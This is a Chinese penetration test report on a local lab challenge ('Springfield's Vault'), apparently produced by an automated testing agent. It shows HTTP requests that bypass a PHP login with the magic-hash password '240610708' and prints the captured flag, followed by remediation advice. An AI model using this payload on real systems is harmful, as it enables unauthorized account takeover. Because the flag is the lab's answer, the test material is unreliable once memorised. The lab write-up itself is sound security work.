@@ -1,0 +1,201 @@
+# PHP 魔术哈希认证绕过渗透测试报告
+
+## 1. 任务概述
+
+### 1.1 目标信息
+
+| 项目 | 内容 |
+|------|------|
+| 目标地址 | http://127.0.0.1:32834/ |
+| 服务指纹 | Apache/2.4.25 (Debian) + PHP/5.6.40 |
+| 应用名称 | Springfield's Vault (AUTH 06) |
+| 测试类型 | Web 认证绕过 |
+
+### 1.2 原始需求
+
+IntelX 情报披露管理员密码 MD5 哈希为 `0e678703625362188185747119782643`，该哈希以 `0e` 开头且后续字符全为数字，符合 PHP 魔术哈希（松散类型比较）特征。任务目标：利用此特征构造可通过认证的明文密码，登录管理员账户并提取 flag。
+
+### 1.3 执行计划
+
+采用分阶段递归逼近策略：
+
+1. 页面结构与登录接口参数分析（确认请求构造模板）
+2. PHP 魔术哈希认证绕过登录验证（正向 + 负向对照）
+3. 认证后 flag 提取与会话维持
+4. 渗透测试结论整理与风险报告输出
+
+---
+
+## 2. 执行过程与结果
+
+### 2.1 子任务 1-1-1: GET /index.php 页面解析
+
+**工具调用**: do_http_request (GET)
+
+**请求**:
+```
+GET /index.php HTTP/1.1
+Host: 127.0.0.1:32834
+```
+
+**关键发现**:
+
+- 响应状态码: HTTP/1.1 200 OK, body 3609 字节
+- 服务器头: `Server: Apache/2.4.25 (Debian)`, `X-Powered-By: PHP/5.6.40`
+- 登录表单结构:
+  - `<form action="index.php" method="POST">`
+  - `<input type="password" name="password">`
+  - 无隐藏字段, 无 JS 动态构造
+
+**确认的请求构造模板**:
+
+| 字段 | 值 |
+|------|-----|
+| URL | http://127.0.0.1:32834/index.php |
+| Method | POST |
+| Content-Type | application/x-www-form-urlencoded |
+| Body | password=\<魔术哈希明文\> |
+
+### 2.2 子任务 1-1-2: GET / 根路径页面解析
+
+**工具调用**: do_http_request (GET)
+
+**请求**:
+```
+GET / HTTP/1.1
+Host: 127.0.0.1:32834
+```
+
+**关键发现**:
+
+- 响应状态码: HTTP/1.1 200 OK, body 3609 字节
+- 内容与 /index.php 完全一致
+- 结论: Apache DirectoryIndex 将 / 映射至 /index.php, 无重定向, 无差异页面
+
+### 2.3 子任务 1-2-1: 候选明文 240610708 提交验证 (核心攻击)
+
+**工具调用**: do_http_request (POST)
+
+**请求原文**:
+```
+POST /index.php HTTP/1.1
+Host: 127.0.0.1:32834
+User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/83.0.4103.116 Safari/537.36
+Content-Length: 18
+Content-Type: application/x-www-form-urlencoded
+
+password=240610708
+```
+
+**响应状态码**: HTTP/1.1 200 OK (body 3751 字节)
+
+**响应关键片段**:
+```html
+<center><h2>Welcome Admin</h2></center>
+<center><h3>Congratulations, here is the flag: flag{b9d4ad78-52b8-4e0b-8e96-01653394513e}</h3></center>
+```
+
+**验证结论**: PHP 魔术哈希松散比较漏洞确认存在。明文 `240610708` 的 MD5 值为 `0e462097431906509019562988736854`，与存储哈希 `0e678703625362188185747119782643` 在 PHP `==` 比较下均被解释为科学计数法 `0 * 10^n = 0`，判定相等，绕过认证成功。
+
+### 2.4 子任务 1-2-2: 负向对照验证
+
+**工具调用**: do_http_request (POST)
+
+**请求原文**:
+```
+POST /index.php HTTP/1.1
+Host: 127.0.0.1:32834
+User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/83.0.4103.116 Safari/537.36
+Content-Length: 22
+Content-Type: application/x-www-form-urlencoded
+
+password=wrongpassword
+```
+
+**响应状态码**: HTTP/1.1 200 OK (body 3693 字节)
+
+**响应关键片段**:
+```html
+<center><h3>Incorrect Vault Password: d7eea11dffaf0936611d58d3c5aff066</h3></center>
+```
+
+**验证结论**: 服务端确实执行了 MD5(password) 与存储哈希的比较逻辑。`wrongpassword` 的 MD5 为 `d7eea11dffaf0936611d58d3c5aff066`（不满足 0e+全数字格式），被正确拒绝。排除了"任意输入均返回 flag"的可能性，确认漏洞为 PHP 松散类型比较导致的魔术哈希认证绕过。
+
+### 2.5 子任务 1-3: 认证后 flag 提取与会话维持
+
+**结论**: Flag 已在子任务 1-2-1 的 POST 响应体中直接获取，无需额外会话维持步骤。目标服务端在认证通过后将 flag 直接渲染在响应 HTML 中，不存在后续需维持会话才能访问的隐藏页面。无 Set-Cookie、无 302 重定向，flag 不依赖会话状态，单次 POST 即完成提取。
+
+### 2.6 子任务 1-4: 渗透测试结论整理与风险报告输出
+
+**工具调用**: cybersecurity-risk
+
+结构化风险记录已通过 cybersecurity-risk 工具落库，包含完整的正向/负向证据、request-file 和 response-file 引用。
+
+---
+
+## 3. 漏洞分析
+
+### 3.1 漏洞类型
+
+PHP 松散类型比较（Type Juggling）导致 MD5 哈希认证绕过，属于 CWE-697（Incorrect Comparison）。
+
+### 3.2 触发原理
+
+PHP 中 `==` 运算符对两个字符串进行比较时，若两者均为数字或科学计数法格式的字符串，会进行数值比较。以 `0e` 开头且后续全为数字的字符串（如 `0e462097431906509019562988736854`）会被 PHP 解释为 `0 * 10^n = 0`。因此，任何满足此格式的 MD5 哈希值在 `==` 比较下均与 `0` 相等，导致不同哈希值之间产生伪碰撞。
+
+### 3.3 利用条件
+
+- 服务端使用 `==` 而非 `===` 对 MD5 哈希进行比对
+- 存储哈希值本身符合 `0e[0-9]+` 格式
+- 攻击者知道或猜到存储哈希的格式特征（本题通过 IntelX 情报获取）
+
+### 3.4 影响评估
+
+| 维度 | 评估 |
+|------|------|
+| 严重度 | Critical |
+| 攻击复杂度 | 极低（单次 HTTP POST） |
+| 所需权限 | 无 |
+| 用户交互 | 无 |
+| 影响范围 | 管理员账户完全接管 |
+
+---
+
+## 4. 交付物
+
+### 4.1 Flag
+
+```
+flag{b9d4ad78-52b8-4e0b-8e96-01653394513e}
+```
+
+### 4.2 触发 Payload
+
+- 明文密码: `240610708`
+- 对应 MD5: `0e462097431906509019562988736854`
+- 存储哈希: `0e678703625362188185747119782643`
+- 比较结果: `0e462097431906509019562988736854 == 0e678703625362188185747119782643` => `true`（均为 0）
+
+### 4.3 证据文件引用
+
+| 文件 | 路径 |
+|------|------|
+| 正向请求包 | /home/djx/yakit-projects/temp/http-request-3677682232.txt |
+| 正向响应包 | /home/djx/yakit-projects/temp/http-response-2085214770.txt |
+| 负向请求包 | /home/djx/yakit-projects/temp/http-request-2278443391.txt |
+| 负向响应包 | /home/djx/yakit-projects/temp/http-response-3208590267.txt |
+
+---
+
+## 5. 修复建议
+
+1. **强制严格比较**: 将 `md5($input) == $stored_hash` 替换为 `md5($input) === $stored_hash`，杜绝类型转换匹配。
+2. **升级哈希算法**: 弃用 MD5，改用 `password_hash()` + `password_verify()` 配合 bcrypt 或 argon2 算法。
+3. **输入格式校验**: 对密码输入做格式校验，拒绝符合魔术哈希模式（`0e[0-9]{30,}`）的提交。
+4. **升级 PHP 版本**: PHP 5.6 已于 2019 年停止安全支持，应升级至受维护版本。
+
+---
+
+## 6. 结论
+
+本次渗透测试成功验证了目标站点 http://127.0.0.1:32834/ 存在 PHP MD5 松散类型比较认证绕过漏洞。通过提交已知魔术哈希明文 `240610708`，在不掌握原始管理员密码的情况下完成认证绕过，获取到 flag: `flag{b9d4ad78-52b8-4e0b-8e96-01653394513e}`。负向对照实验确认服务端确实执行了密码校验逻辑，漏洞根因为 `==` 运算符的类型转换行为。风险报告已通过 cybersecurity-risk 工具落库。
